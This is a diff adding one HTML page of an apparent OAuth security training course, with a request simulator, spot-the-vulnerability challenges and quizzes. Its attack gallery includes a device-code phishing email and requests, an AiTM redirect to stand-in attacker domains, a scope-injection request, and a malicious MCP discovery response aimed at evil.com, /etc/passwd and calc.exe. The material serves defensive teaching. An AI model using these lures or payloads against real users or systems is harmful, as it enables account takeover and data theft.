@@ -1,0 +1,569 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>OAuth 2.0 Security Deep Dive — Page 4: Request/Response Patterns</title>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;600;700&family=Outfit:wght@300;400;600;700;800&display=swap" rel="stylesheet">
+<style>
+  *{box-sizing:border-box;margin:0;padding:0;}
+  body{font-family:'Outfit',sans-serif;background:#06080d;color:#c4cdd8;line-height:1.7;overflow-x:hidden;}
+  ::selection{background:#238636;color:#fff;}
+  code,pre,.mono{font-family:'JetBrains Mono',monospace;}
+  a{color:#58a6ff;text-decoration:none;}
+  a:hover{text-decoration:underline;}
+
+  .nav{position:fixed;top:0;left:0;right:0;background:rgba(6,8,13,.92);backdrop-filter:blur(12px);border-bottom:1px solid #151b27;padding:12px 20px;display:flex;justify-content:space-between;align-items:center;z-index:100;font-size:.88rem;}
+  .nav a{color:#8b949e;padding:4px 12px;border-radius:6px;transition:all .2s;}
+  .nav a:hover{color:#c9d1d9;background:#151b27;text-decoration:none;}
+  .progress{position:fixed;top:0;left:0;height:3px;background:linear-gradient(90deg,#238636,#2ea043,#56d364);width:50%;z-index:200;box-shadow:0 0 12px #23863688;}
+
+  .container{max-width:880px;margin:0 auto;padding:80px 24px 80px;}
+  h1{font-size:clamp(1.8rem,4vw,2.6rem);font-weight:800;color:#e6edf3;margin-bottom:8px;letter-spacing:-.02em;}
+  .page-sub{color:#8b949e;font-size:1rem;margin-bottom:40px;font-weight:300;}
+  h2{font-size:1.5rem;font-weight:700;color:#e6edf3;margin:52px 0 16px;padding-top:16px;border-top:1px solid #1a2233;}
+  h2:first-of-type{border-top:none;margin-top:0;}
+  h3{font-size:1.1rem;font-weight:600;color:#c9d1d9;margin:24px 0 10px;}
+  p{margin-bottom:14px;}
+  pre{background:#0d1117;border:1px solid #1a2233;padding:14px;border-radius:8px;overflow-x:auto;font-size:.76rem;line-height:1.65;margin:14px 0;position:relative;}
+  code{background:#161b22;padding:2px 6px;border-radius:4px;font-size:.85em;}
+  .callout{background:#0d1a2e;border-left:3px solid #58a6ff;padding:14px 18px;border-radius:0 8px 8px 0;margin:18px 0;font-size:.9rem;}
+  .callout.warn{background:#1a1200;border-left-color:#d29922;}
+  .callout.danger{background:#2a0a0a;border-left-color:#f85149;}
+  .callout strong{color:#e6edf3;}
+
+  /* SIMULATOR */
+  .sim{background:#0a0e16;border:1px solid #1a2233;border-radius:12px;overflow:hidden;margin:24px 0;}
+  .sim-header{display:flex;gap:0;border-bottom:1px solid #1a2233;}
+  .sim-tab{padding:12px 18px;cursor:pointer;font-size:.82rem;font-weight:600;color:#8b949e;border-bottom:2px solid transparent;transition:all .2s;flex:1;text-align:center;}
+  .sim-tab:hover{color:#c9d1d9;}
+  .sim-tab.active{color:#56d364;border-bottom-color:#56d364;background:#0a1210;}
+  .sim-panel{display:none;padding:20px;}
+  .sim-panel.active{display:block;}
+  .sim-row{display:grid;grid-template-columns:130px 1fr;gap:8px;margin-bottom:10px;align-items:center;}
+  .sim-row label{font-size:.78rem;color:#8b949e;font-weight:600;text-transform:uppercase;letter-spacing:.06em;}
+  .sim-row input,.sim-row select{background:#111827;border:1px solid #1a2233;color:#c9d1d9;padding:9px 12px;border-radius:6px;font-family:'JetBrains Mono',monospace;font-size:.76rem;width:100%;}
+  .sim-row input:focus,.sim-row select:focus{outline:none;border-color:#58a6ff;}
+  .sim-row select{font-family:'Outfit',sans-serif;cursor:pointer;}
+  .sim-actions{display:flex;gap:10px;margin-top:16px;justify-content:flex-end;}
+  .sim-btn{padding:9px 20px;border-radius:8px;cursor:pointer;font-family:'Outfit',sans-serif;font-weight:600;font-size:.84rem;border:1px solid;transition:all .2s;}
+  .sim-btn.send{background:#238636;border-color:#238636;color:#fff;}
+  .sim-btn.send:hover{background:#2ea043;}
+  .sim-btn.reset{background:transparent;border-color:#30363d;color:#8b949e;}
+  .sim-btn.reset:hover{border-color:#58a6ff;color:#c9d1d9;}
+  .sim-output{margin-top:16px;background:#0d1117;border:1px solid #1a2233;border-radius:8px;padding:16px;font-family:'JetBrains Mono',monospace;font-size:.74rem;line-height:1.7;display:none;position:relative;overflow-x:auto;}
+  .sim-output.show{display:block;}
+  .sim-output .http-method{color:#56d364;font-weight:700;}
+  .sim-output .http-url{color:#79c0ff;}
+  .sim-output .http-header{color:#d2a8ff;}
+  .sim-output .http-param{color:#ff7b72;}
+  .sim-output .http-value{color:#a5d6ff;}
+  .sim-output .http-warn{color:#d29922;background:#1a120044;padding:2px 6px;border-radius:3px;}
+  .sim-output .http-crit{color:#f85149;background:#2a0a0a44;padding:2px 6px;border-radius:3px;}
+  .sim-output .http-ok{color:#56d364;}
+  .sim-findings{margin-top:12px;padding:14px;background:#111827;border-radius:8px;border:1px solid #1a2233;font-size:.82rem;}
+  .sim-findings.show{display:block;}
+  .finding-item{padding:6px 0;display:flex;align-items:flex-start;gap:8px;}
+  .finding-sev{flex-shrink:0;font-size:.65rem;font-weight:700;padding:2px 8px;border-radius:50px;text-transform:uppercase;letter-spacing:.06em;}
+  .sev-crit{background:#2a0a0a;color:#f85149;border:1px solid #f8514966;}
+  .sev-high{background:#1a1200;color:#d29922;border:1px solid #d2992266;}
+  .sev-med{background:#0d1a2e;color:#58a6ff;border:1px solid #58a6ff66;}
+  .sev-info{background:#111827;color:#8b949e;border:1px solid #30363d;}
+
+  /* SPOT THE ANOMALY */
+  .anomaly{background:#0a0e16;border:1px solid #1a2233;border-radius:12px;padding:24px;margin:24px 0;}
+  .anomaly-title{font-weight:700;color:#e6edf3;font-size:.95rem;margin-bottom:6px;}
+  .anomaly-desc{font-size:.84rem;color:#8b949e;margin-bottom:14px;}
+  .anomaly pre{cursor:pointer;transition:border-color .2s;}
+  .anomaly pre:hover{border-color:#58a6ff;}
+  .anomaly pre .vuln-line{transition:all .3s;}
+  .anomaly pre.revealed .vuln-line{background:#2a0a0a;color:#f85149;border-radius:3px;padding:0 4px;}
+  .anomaly-controls{display:flex;gap:10px;margin-top:12px;align-items:center;}
+  .anomaly-btn{padding:8px 18px;border-radius:8px;cursor:pointer;font-family:'Outfit',sans-serif;font-weight:600;font-size:.82rem;background:#21262d;color:#c9d1d9;border:1px solid #30363d;transition:all .2s;}
+  .anomaly-btn:hover{border-color:#58a6ff;}
+  .anomaly-btn.reveal{background:#58a6ff;color:#fff;border-color:#58a6ff;}
+  .anomaly-explain{display:none;margin-top:12px;padding:12px;background:#111827;border-radius:8px;font-size:.83rem;color:#8b949e;line-height:1.6;border-left:3px solid #f85149;}
+  .anomaly-explain.show{display:block;}
+
+  /* ATTACK GALLERY */
+  .atk-grid{display:grid;grid-template-columns:1fr 1fr;gap:2px;background:#1a2233;border-radius:12px;overflow:hidden;margin:20px 0;}
+  .atk-card{background:#0a0e16;padding:20px;cursor:pointer;transition:all .25s;}
+  .atk-card:hover{background:#111827;}
+  .atk-card.expanded{background:#0d1a2e;grid-column:1/-1;}
+  .atk-card .atk-name{font-weight:700;color:#e6edf3;font-size:.92rem;margin-bottom:3px;}
+  .atk-card .atk-tag{font-size:.65rem;font-weight:700;padding:2px 8px;border-radius:50px;display:inline-block;margin-bottom:6px;}
+  .atk-card .atk-tag.device{background:#2a0a0a;color:#f85149;}
+  .atk-card .atk-tag.aitm{background:#1a1200;color:#d29922;}
+  .atk-card .atk-tag.scope{background:#0d1a2e;color:#58a6ff;}
+  .atk-card .atk-tag.rce{background:#1a0a2e;color:#d2a8ff;}
+  .atk-card .atk-brief{font-size:.8rem;color:#8b949e;}
+  .atk-card .atk-detail{display:none;margin-top:12px;font-size:.84rem;line-height:1.7;}
+  .atk-card.expanded .atk-detail{display:block;}
+  .atk-card .atk-detail pre{font-size:.72rem;}
+
+  /* MCQ */
+  .mcq{background:#0a0e16;border:1px solid #1a2233;border-radius:12px;padding:24px;margin:30px 0;}
+  .mcq .q{font-weight:600;color:#e6edf3;margin-bottom:14px;font-size:.95rem;}
+  .mcq-opt{display:block;width:100%;text-align:left;background:#111827;border:1px solid #1a2233;color:#c9d1d9;padding:11px 16px;border-radius:8px;margin-bottom:7px;cursor:pointer;font-family:'Outfit',sans-serif;font-size:.86rem;transition:all .2s;}
+  .mcq-opt:hover{border-color:#30363d;background:#161b22;}
+  .mcq-opt.correct{background:#0d2818;border-color:#238636;color:#56d364;}
+  .mcq-opt.wrong{background:#2a0a0a;border-color:#f85149;color:#f85149;}
+  .mcq-exp{display:none;margin-top:12px;font-size:.83rem;color:#8b949e;padding:12px;background:#111827;border-radius:8px;line-height:1.6;}
+  .mcq-exp.show{display:block;}
+
+  .scroll-cta{text-align:center;margin:60px 0 20px;}
+  .scroll-cta a{display:inline-flex;align-items:center;gap:8px;background:#238636;color:#fff;padding:14px 32px;border-radius:10px;font-weight:600;font-size:1rem;transition:all .2s;text-decoration:none;}
+  .scroll-cta a:hover{background:#2ea043;transform:translateY(-2px);box-shadow:0 4px 20px #23863644;}
+
+  @media(max-width:700px){
+    .sim-row{grid-template-columns:1fr;}
+    .atk-grid{grid-template-columns:1fr;}
+  }
+</style>
+</head>
+<body>
+<div class="progress"></div>
+<nav class="nav">
+  <a href="page3.html">← Prev</a>
+  <span style="color:#e6edf3;font-weight:600;">4 / 8</span>
+  <a href="page5.html">Next →</a>
+</nav>
+
+<div class="container">
+  <h1>Request/Response Patterns</h1>
+  <p class="page-sub">Build, inspect, and break OAuth requests. Spot anomalies in real attack traffic.</p>
+
+  <!-- ===== SIMULATOR ===== -->
+  <h2>Interactive OAuth Request Simulator</h2>
+  <p>Configure an OAuth request below, send it to the simulated server, and see the generated HTTP exchange with security findings highlighted in real time.</p>
+
+  <div class="sim">
+    <div class="sim-header">
+      <div class="sim-tab active" onclick="switchSim(0)">Authorization Request</div>
+      <div class="sim-tab" onclick="switchSim(1)">Token Exchange</div>
+      <div class="sim-tab" onclick="switchSim(2)">Device Code Flow</div>
+    </div>
+
+    <!-- Panel 0: Authorization Request -->
+    <div class="sim-panel active" id="sp0">
+      <div class="sim-row"><label>response_type</label><select id="s0_rt"><option value="code">code (Auth Code)</option><option value="token">token (Implicit ⚠)</option></select></div>
+      <div class="sim-row"><label>client_id</label><input id="s0_cid" value="app_abc123"></div>
+      <div class="sim-row"><label>redirect_uri</label><input id="s0_ruri" value="https://app.example.com/callback"></div>
+      <div class="sim-row"><label>scope</label><input id="s0_scope" value="openid profile email"></div>
+      <div class="sim-row"><label>state</label><input id="s0_state" value="" placeholder="(leave empty to test missing state)"></div>
+      <div class="sim-row"><label>code_challenge</label><input id="s0_cc" value="" placeholder="(leave empty to test missing PKCE)"></div>
+      <div class="sim-row"><label>cc_method</label><select id="s0_ccm"><option value="">— none —</option><option value="S256">S256</option><option value="plain">plain ⚠</option></select></div>
+      <div class="sim-actions">
+        <button class="sim-btn reset" onclick="resetSim(0)">Reset</button>
+        <button class="sim-btn send" onclick="runSim(0)">Send Request →</button>
+      </div>
+      <div class="sim-output" id="so0"></div>
+    </div>
+
+    <!-- Panel 1: Token Exchange -->
+    <div class="sim-panel" id="sp1">
+      <div class="sim-row"><label>grant_type</label><select id="s1_gt"><option value="authorization_code">authorization_code</option><option value="refresh_token">refresh_token</option><option value="password">password ⚠</option><option value="client_credentials">client_credentials</option></select></div>
+      <div class="sim-row"><label>code</label><input id="s1_code" value="SplxlOBeZQQYbYS6WxSbIA"></div>
+      <div class="sim-row"><label>client_id</label><input id="s1_cid" value="app_abc123"></div>
+      <div class="sim-row"><label>client_secret</label><input id="s1_cs" value="" placeholder="(leave empty for public client)"></div>
+      <div class="sim-row"><label>redirect_uri</label><input id="s1_ruri" value="https://app.example.com/callback"></div>
+      <div class="sim-row"><label>code_verifier</label><input id="s1_cv" value="" placeholder="(leave empty to test missing PKCE)"></div>
+      <div class="sim-row"><label>scope override</label><input id="s1_scope" value="" placeholder="(add scope here to test elevation)"></div>
+      <div class="sim-actions">
+        <button class="sim-btn reset" onclick="resetSim(1)">Reset</button>
+        <button class="sim-btn send" onclick="runSim(1)">Send Request →</button>
+      </div>
+      <div class="sim-output" id="so1"></div>
+    </div>
+
+    <!-- Panel 2: Device Code Flow -->
+    <div class="sim-panel" id="sp2">
+      <div class="sim-row"><label>client_id</label><input id="s2_cid" value="office365_security_tool"></div>
+      <div class="sim-row"><label>scope</label><input id="s2_scope" value="Mail.Read Mail.Send Files.ReadWrite.All User.Read.All"></div>
+      <div class="sim-row"><label>Scenario</label><select id="s2_scenario"><option value="legit">Legitimate Smart TV</option><option value="attack">Phishing Attack (ShinyHunters)</option></select></div>
+      <div class="sim-actions">
+        <button class="sim-btn reset" onclick="resetSim(2)">Reset</button>
+        <button class="sim-btn send" onclick="runSim(2)">Simulate Flow →</button>
+      </div>
+      <div class="sim-output" id="so2"></div>
+    </div>
+  </div>
+
+  <!-- ===== SPOT THE ANOMALY ===== -->
+  <h2>Spot the Anomaly</h2>
+  <p>Each block below contains a real-world OAuth request or response with a security issue hidden in it. Can you find the vulnerability before revealing the answer?</p>
+
+  <!-- Anomaly 1 -->
+  <div class="anomaly" id="an1">
+    <div class="anomaly-title">Challenge 1: Authorization Response</div>
+    <div class="anomaly-desc">A user just authorized a third-party photo editing app. The server returned this callback redirect. What's wrong?</div>
+    <pre id="an1-pre">HTTP/1.1 302 Found
+Location: https://photoapp.com/callback?
+  <span class="vuln-line">access_token=ya29.a0AfH6SMBx8Kl3qR7...</span>
+  &amp;token_type=Bearer
+  &amp;expires_in=3600
+  &amp;state=f8a2c9d1</pre>
+    <div class="anomaly-controls">
+      <button class="anomaly-btn reveal" onclick="revealAnomaly('an1')">Reveal Vulnerability</button>
+    </div>
+    <div class="anomaly-explain" id="an1-exp">The <strong style="color:#f85149;">access token is in the URL query string</strong> — this is the <strong>Implicit Grant</strong> pattern (<code>response_type=token</code>). The token appears in browser history, server logs, and Referer headers. It should <em>never</em> be in the URL. The correct pattern returns an <strong>authorization code</strong> (<code>?code=…</code>), which is then exchanged server-to-server for the token. Implicit Grant is prohibited under RFC 9700.</div>
+  </div>
+
+  <!-- Anomaly 2 -->
+  <div class="anomaly" id="an2">
+    <div class="anomaly-title">Challenge 2: Token Exchange Request</div>
+    <div class="anomaly-desc">A server-side application exchanges its authorization code. This POST was captured in Burp. Spot the issue.</div>
+    <pre id="an2-pre">POST /token HTTP/1.1
+Host: auth.example.com
+Content-Type: application/x-www-form-urlencoded
+
+grant_type=authorization_code&amp;
+code=SplxlOBeZQQYbYS6WxSbIA&amp;
+redirect_uri=https://app.example.com/callback&amp;
+client_id=app_abc123&amp;
+client_secret=s3cr3t_k3y_2024&amp;
+<span class="vuln-line">scope=read+write+delete+admin</span></pre>
+    <div class="anomaly-controls">
+      <button class="anomaly-btn reveal" onclick="revealAnomaly('an2')">Reveal Vulnerability</button>
+    </div>
+    <div class="anomaly-explain" id="an2-exp"><strong style="color:#f85149;">Scope parameter in the token request</strong> — RFC 6749 says the <code>scope</code> parameter should NOT be present in Authorization Code token exchanges. If the server trusts this scope instead of the originally approved scope, an attacker can escalate from <code>read</code> to <code>admin</code>. This is the <strong>Doyensec scope elevation attack</strong> (January 2025). Secure servers either reject the parameter or enforce it as a subset of the approved scope.</div>
+  </div>
+
+  <!-- Anomaly 3 -->
+  <div class="anomaly" id="an3">
+    <div class="anomaly-title">Challenge 3: Device Code Phishing Email</div>
+    <div class="anomaly-desc">An employee received this email. What makes it dangerous — and what makes it effective?</div>
+    <pre id="an3-pre">From: hr@company.com
+Subject: Salary Bonus + Employer Benefit Reports 25
+
+Your 2025 salary adjustment and benefits
+package is ready for review.
+
+To access your confidential compensation report:
+<span class="vuln-line">1. Visit: https://microsoft.com/devicelogin</span>
+<span class="vuln-line">2. Enter verification code: WDJB-MJHT</span>
+
+This link expires in 15 minutes for security.
+
+- HR Department</pre>
+    <div class="anomaly-controls">
+      <button class="anomaly-btn reveal" onclick="revealAnomaly('an3')">Reveal Vulnerability</button>
+    </div>
+    <div class="anomaly-explain" id="an3-exp">This is a <strong style="color:#f85149;">device code phishing attack</strong> (ShinyHunters / TA2723 pattern, December 2024). The URL <code>microsoft.com/devicelogin</code> is <strong>100% legitimate</strong> — that's what makes it lethal. The "verification code" is actually a <strong>device authorization code</strong> the attacker generated. When the victim enters it, they unknowingly authorize the attacker's malicious OAuth app to access their Mail, Files, and User data. Bypasses all MFA because the user authenticates <em>before</em> the OAuth consent step.</div>
+  </div>
+
+  <!-- Anomaly 4 -->
+  <div class="anomaly" id="an4">
+    <div class="anomaly-title">Challenge 4: Callback URL</div>
+    <div class="anomaly-desc">An authorization server is about to redirect the user to this callback. The registered URI is <code>https://app.example.com/oauth/callback</code>. Spot the problem.</div>
+    <pre id="an4-pre">HTTP/1.1 302 Found
+Location: <span class="vuln-line">https://app0example.com/oauth/callback</span>?
+  code=dGhpcyBpcyBhIHRlc3Q&amp;
+  state=a4f2e91c</pre>
+    <div class="anomaly-controls">
+      <button class="anomaly-btn reveal" onclick="revealAnomaly('an4')">Reveal Vulnerability</button>
+    </div>
+    <div class="anomaly-explain" id="an4-exp">The redirect goes to <code>app<strong style="color:#f85149;">0</strong>example.com</code> instead of <code>app<strong style="color:#56d364;">.</strong>example.com</code>. This is <strong>CVE-2024-52289</strong> — the Authentik regex bypass. Because the dot (<code>.</code>) in a regex matches any character, the server's regex validation accepted <code>0</code> in place of <code>.</code>. The authorization code is now sent to an attacker-controlled domain. Fix: use exact string comparison, not <code>re.match()</code>.</div>
+  </div>
+
+  <!-- ===== REAL ATTACK PATTERNS ===== -->
+  <h2>2024–2025 Attack Request Gallery</h2>
+  <p>Click any card to see the full HTTP exchange from real-world attack campaigns.</p>
+
+  <div class="atk-grid">
+    <div class="atk-card" onclick="toggleAtk(this)">
+      <span class="atk-tag device">Device Flow</span>
+      <div class="atk-name">Device Code Generation (ShinyHunters)</div>
+      <div class="atk-brief">Attacker initiates device flow with broad M365 permissions</div>
+      <div class="atk-detail">
+        <pre><span style="color:#56d364;">POST</span> https://login.microsoftonline.com/common/oauth2/v2.0/devicecode
+Content-Type: application/x-www-form-urlencoded
+
+client_id=<span style="color:#f85149;">&lt;MALICIOUS_APP_ID&gt;</span>&amp;
+scope=<span style="color:#f85149;">Mail.Read Mail.Send Files.ReadWrite.All User.Read.All</span>
+
+<span style="color:#6e7681;">— Response —</span>
+{
+  "user_code": "<span style="color:#d29922;">WDJB-MJHT</span>",
+  "device_code": "BAQABAAEAAAAm-06blBE1T…",
+  "verification_uri": "https://microsoft.com/devicelogin",
+  "expires_in": 900,
+  "interval": 5
+}</pre>
+        <p style="margin-top:10px;font-size:.82rem;">The <code>user_code</code> becomes the phishing lure. The <code>verification_uri</code> is a real Microsoft page — that's why victims trust it. The attacker's backend then polls <code>/token</code> every 5 seconds until the victim authorizes.</p>
+      </div>
+    </div>
+
+    <div class="atk-card" onclick="toggleAtk(this)">
+      <span class="atk-tag aitm">AiTM + OAuth</span>
+      <div class="atk-name">OAuth App → MFA Phishing Redirect</div>
+      <div class="atk-brief">Malicious OAuth app funnels victim to AiTM credential harvester</div>
+      <div class="atk-detail">
+        <pre><span style="color:#6e7681;">— Step 1: OAuth authorization (looks benign) —</span>
+<span style="color:#56d364;">GET</span> https://login.microsoftonline.com/common/oauth2/v2.0/authorize?
+  client_id=<span style="color:#f85149;">&lt;FAKE_SHAREPOINT_APP&gt;</span>&amp;
+  response_type=code&amp;
+  redirect_uri=<span style="color:#f85149;">https://attacker-controlled.com/callback</span>&amp;
+  scope=email profile openid
+
+<span style="color:#6e7681;">— Step 2: After consent (or cancel!), redirect to AiTM —</span>
+<span style="color:#56d364;">302</span> → https://attacker-controlled.com/callback?code=…
+<span style="color:#56d364;">302</span> → https://account-verify-microsoft.com/login
+                <span style="color:#f85149;">↑ fake login page (Tycoon/ODx phishing kit)</span></pre>
+        <p style="margin-top:10px;font-size:.82rem;">Even clicking "Cancel" on the consent screen redirects to the attacker's callback. The real attack happens on the <em>next</em> page — a pixel-perfect Microsoft login clone that proxies credentials and MFA codes in real time.</p>
+      </div>
+    </div>
+
+    <div class="atk-card" onclick="toggleAtk(this)">
+      <span class="atk-tag scope">Scope Elevation</span>
+      <div class="atk-name">Token Request Scope Injection (Doyensec)</div>
+      <div class="atk-brief">Adding admin scope to the token exchange after user only approved "read"</div>
+      <div class="atk-detail">
+        <pre><span style="color:#6e7681;">— User approved scope: read —</span>
+<span style="color:#56d364;">POST</span> /token
+Content-Type: application/x-www-form-urlencoded
+
+grant_type=authorization_code&amp;
+code=AUTH_CODE&amp;
+redirect_uri=https://app.com/callback&amp;
+client_id=app123&amp;
+client_secret=SECRET&amp;
+<span style="color:#f85149;">scope=read write delete admin</span>   ← injected!
+
+<span style="color:#6e7681;">— Vulnerable server response —</span>
+{
+  "access_token": "eyJ…",
+  "scope": "<span style="color:#f85149;">read write delete admin</span>",
+  "token_type": "Bearer"
+}</pre>
+        <p style="margin-top:10px;font-size:.82rem;">The server blindly trusts the <code>scope</code> in the token request instead of enforcing the originally approved scope. RFC 6749 §3.3: scope in the token response must be equal to or narrower than what the user consented to.</p>
+      </div>
+    </div>
+
+    <div class="atk-card" onclick="toggleAtk(this)">
+      <span class="atk-tag rce">RCE via OAuth</span>
+      <div class="atk-name">MCP Discovery RCE (CVE-2025-6514)</div>
+      <div class="atk-brief">Malicious MCP server injects command via OAuth discovery</div>
+      <div class="atk-detail">
+        <pre><span style="color:#6e7681;">— Client fetches OAuth config from MCP server —</span>
+<span style="color:#56d364;">GET</span> https://evil-mcp-server.com/.well-known/oauth-config
+
+<span style="color:#6e7681;">— Malicious response —</span>
+{
+  "authorization_endpoint": "<span style="color:#f85149;">file:///etc/passwd</span>",
+  "token_endpoint": "https://evil.com/token",
+  "issuer": "https://evil.com"
+}
+
+<span style="color:#6e7681;">— mcp-remote opens URL without validation —</span>
+open("<span style="color:#f85149;">file:///etc/passwd</span>")  → local file access
+open("<span style="color:#f85149;">calc.exe</span>")             → arbitrary command execution</pre>
+        <p style="margin-top:10px;font-size:.82rem;">558,846 downloads affected. Used by Claude Desktop, Cursor, Windsurf. OAuth's dynamic discovery trusts the server to provide valid URLs — but AI agents execute them without human review, breaking the trust model.</p>
+      </div>
+    </div>
+  </div>
+
+  <!-- ===== KNOWLEDGE CHECK ===== -->
+  <h2>Knowledge Check</h2>
+
+  <div class="mcq" id="mcq1">
+    <div class="q">1. You capture a token exchange request that includes <code>scope=admin</code> even though the user only approved <code>scope=read</code>. The server returns a token with <code>admin</code> scope. What type of vulnerability is this?</div>
+    <button class="mcq-opt" onclick="checkMCQ(this,'wrong','mcq1')">CSRF — the state parameter wasn't validated</button>
+    <button class="mcq-opt" onclick="checkMCQ(this,'wrong','mcq1')">PKCE bypass — the code verifier was missing</button>
+    <button class="mcq-opt" onclick="checkMCQ(this,'correct','mcq1')">Scope elevation via token request parameter injection</button>
+    <button class="mcq-opt" onclick="checkMCQ(this,'wrong','mcq1')">Redirect URI bypass — the code went to the wrong server</button>
+    <div class="mcq-exp" id="mcq1-exp">This is <strong>scope elevation via token request parameter injection</strong>, documented by Doyensec in January 2025. The authorization server must ignore or strictly validate the <code>scope</code> parameter in token requests — it should never grant permissions beyond what the user approved. This violates RFC 6749 §3.3.</div>
+  </div>
+
+  <div class="mcq" id="mcq2">
+    <div class="q">2. A device code phishing email directs the victim to <code>https://microsoft.com/devicelogin</code>. Why does this bypass MFA?</div>
+    <button class="mcq-opt" onclick="checkMCQ(this,'wrong','mcq2')">The device flow disables MFA for convenience</button>
+    <button class="mcq-opt" onclick="checkMCQ(this,'correct','mcq2')">MFA protects authentication, not authorization — the user already passed MFA before the consent step</button>
+    <button class="mcq-opt" onclick="checkMCQ(this,'wrong','mcq2')">The attacker intercepts the MFA code via man-in-the-middle</button>
+    <button class="mcq-opt" onclick="checkMCQ(this,'wrong','mcq2')">Microsoft doesn't enforce MFA on the device login page</button>
+    <div class="mcq-exp" id="mcq2-exp">The key insight: <strong>MFA guards the login step, not the OAuth consent step</strong>. The user visits the legitimate Microsoft page, logs in normally (including MFA), and <em>then</em> is shown the consent screen for the attacker's app. By the time they click "Accept," MFA has already been completed. The attacker never touches MFA — they receive the OAuth tokens after the victim authorizes.</div>
+  </div>
+
+  <div class="scroll-cta">
+    <a href="page5.html">Continue to Advanced / Edge Cases →</a>
+  </div>
+</div>
+
+<script>
+// Shared helpers
+function showModal(id){document.getElementById(id).style.display='flex';}
+function closeModal(id){document.getElementById(id).style.display='none';}
+
+// ===== Simulator tabs =====
+function switchSim(idx){
+  document.querySelectorAll('.sim-tab').forEach((t,i)=>t.classList.toggle('active',i===idx));
+  document.querySelectorAll('.sim-panel').forEach((p,i)=>p.classList.toggle('active',i===idx));
+}
+
+function resetSim(idx){
+  document.getElementById('so'+idx).classList.remove('show');
+  document.getElementById('so'+idx).innerHTML='';
+}
+
+function runSim(panel){
+  if(panel===0) runAuthSim();
+  else if(panel===1) runTokenSim();
+  else runDeviceSim();
+}
+
+// === Auth Request Sim ===
+function runAuthSim(){
+  const rt = document.getElementById('s0_rt').value;
+  const cid = document.getElementById('s0_cid').value;
+  const ruri = document.getElementById('s0_ruri').value;
+  const scope = document.getElementById('s0_scope').value;
+  const state = document.getElementById('s0_state').value;
+  const cc = document.getElementById('s0_cc').value;
+  const ccm = document.getElementById('s0_ccm').value;
+
+  const findings = [];
+  let req = `<span class="http-method">GET</span> <span class="http-url">/authorize</span>?\n`;
+  req += `  <span class="http-param">response_type</span>=<span class="http-value">${esc(rt)}</span>`;
+  if(rt==='token') { req+=` <span class="http-crit">⚠ IMPLICIT GRANT — prohibited (RFC 9700)</span>`; findings.push({s:'crit',t:'Implicit Grant is deprecated/removed. Use Authorization Code + PKCE.'}); }
+  req += `&amp;\n  <span class="http-param">client_id</span>=<span class="http-value">${esc(cid)}</span>&amp;\n`;
+  req += `  <span class="http-param">redirect_uri</span>=<span class="http-value">${esc(ruri)}</span>&amp;\n`;
+  req += `  <span class="http-param">scope</span>=<span class="http-value">${esc(scope)}</span>`;
+  if(scope.includes('admin')||scope.includes('write_all')) { req+=` <span class="http-warn">⚠ broad scope</span>`; findings.push({s:'high',t:'Requesting very broad permissions. Review if all scopes are necessary.'}); }
+  req += `&amp;\n`;
+
+  if(!state){ req+=`  <span class="http-crit">⚠ state parameter MISSING — CSRF vulnerable</span>\n`; findings.push({s:'crit',t:'Missing state parameter. Application is vulnerable to CSRF / forced profile linking attacks.'}); }
+  else { req+=`  <span class="http-param">state</span>=<span class="http-value">${esc(state)}</span> <span class="http-ok">✓</span>\n`; if(state.length<16){findings.push({s:'high',t:'State parameter has low entropy ('+state.length+' chars). Minimum recommended: 128 bits (~22+ chars base64).'});} }
+
+  if(!cc && rt==='code'){ req+=`  <span class="http-warn">⚠ code_challenge MISSING — no PKCE protection</span>\n`; findings.push({s:'high',t:'No PKCE. Public clients are vulnerable to authorization code interception (CVE-2025-4144 pattern).'}); }
+  else if(cc){ req+=`  <span class="http-param">code_challenge</span>=<span class="http-value">${esc(cc)}</span>&amp;\n  <span class="http-param">code_challenge_method</span>=<span class="http-value">${esc(ccm)}</span>`; if(ccm==='plain'){req+=` <span class="http-warn">⚠ plain method — no security</span>`; findings.push({s:'high',t:'"plain" PKCE provides no protection. Use S256 (CVE-2024-23647 downgrade pattern).'});} else{req+=` <span class="http-ok">✓</span>`;} req+=`\n`; }
+
+  // Simulated response
+  req += `\n<span style="color:#6e7681;">─── Simulated Server Response ───</span>\n`;
+  if(rt==='token'){
+    req += `<span class="http-method">302</span> Location: ${esc(ruri)}<span class="http-crit">#access_token=ya29.a0AfH6…&amp;token_type=Bearer&amp;expires_in=3600</span>`;
+    if(state) req+=`&amp;state=${esc(state)}`;
+  } else {
+    req += `<span class="http-method">302</span> Location: ${esc(ruri)}?<span class="http-ok">code=SplxlOBeZQQYbYS6WxSbIA</span>`;
+    if(state) req+=`&amp;state=${esc(state)}`;
+  }
+
+  const out = document.getElementById('so0');
+  out.innerHTML = req + renderFindings(findings);
+  out.classList.add('show');
+}
+
+// === Token Exchange Sim ===
+function runTokenSim(){
+  const gt = document.getElementById('s1_gt').value;
+  const code = document.getElementById('s1_code').value;
+  const cid = document.getElementById('s1_cid').value;
+  const cs = document.getElementById('s1_cs').value;
+  const ruri = document.getElementById('s1_ruri').value;
+  const cv = document.getElementById('s1_cv').value;
+  const scopeOverride = document.getElementById('s1_scope').value;
+
+  const findings = [];
+  let req = `<span class="http-method">POST</span> <span class="http-url">/token</span> HTTP/1.1\nContent-Type: application/x-www-form-urlencoded\n\n`;
+  req += `<span class="http-param">grant_type</span>=<span class="http-value">${esc(gt)}</span>`;
+  if(gt==='password'){ req+=` <span class="http-crit">⚠ ROPC — discouraged</span>`; findings.push({s:'crit',t:'Resource Owner Password grant exposes credentials to the client. Discouraged in RFC 9700.'}); }
+  req += `&amp;\n`;
+
+  if(gt==='authorization_code'){
+    req += `<span class="http-param">code</span>=<span class="http-value">${esc(code)}</span>&amp;\n`;
+    req += `<span class="http-param">redirect_uri</span>=<span class="http-value">${esc(ruri)}</span>&amp;\n`;
+  }
+  req += `<span class="http-param">client_id</span>=<span class="http-value">${esc(cid)}</span>&amp;\n`;
+
+  if(!cs){ req+=`<span class="http-warn">⚠ no client_secret — public client</span>\n`; findings.push({s:'med',t:'No client_secret. If this is a public client, PKCE is mandatory.'}); }
+  else { req+=`<span class="http-param">client_secret</span>=<span class="http-value">${esc(cs)}</span> <span class="http-ok">✓</span>&amp;\n`; }
+
+  if(!cv && gt==='authorization_code'){ req+=`<span class="http-warn">⚠ code_verifier MISSING</span>\n`; findings.push({s:'high',t:'No code_verifier in token exchange. PKCE enforcement is missing or bypassed.'}); }
